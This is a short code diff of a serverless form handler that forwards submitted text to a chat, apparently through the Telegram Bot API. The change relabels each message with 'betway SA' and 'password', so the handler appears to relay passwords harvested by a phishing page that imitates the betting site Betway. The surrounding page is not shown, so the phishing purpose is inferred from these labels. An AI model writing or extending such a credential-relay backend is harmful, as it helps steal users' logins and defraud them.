@@ -36,9 +36,14 @@ module.exports = async (req, res) => {
         body: JSON.stringify({
   chat_id: chatId,
   text:
-    `NEW WEBSITE SUBMISSION\n\n` +
-    `Form: ${form || "Website form"}\n\n` +
-    `${text}`,
+  `━━━━━━━━━━━━━━━━━━\n` +
+  `📩  betway SA\n` +
+  `━━━━━━━━━━━━━━━━━━\n\n` +
+  `🔑 password\n` +
+  `━━━━━━━━━━━━━━━━━━\n` +
+  `${text}\n\n` +
+  `━━━━━━━━━━━━━━━━━━\n` +
+  `🤖 Website Notification`,
   reply_markup: {
     inline_keyboard: [
       [
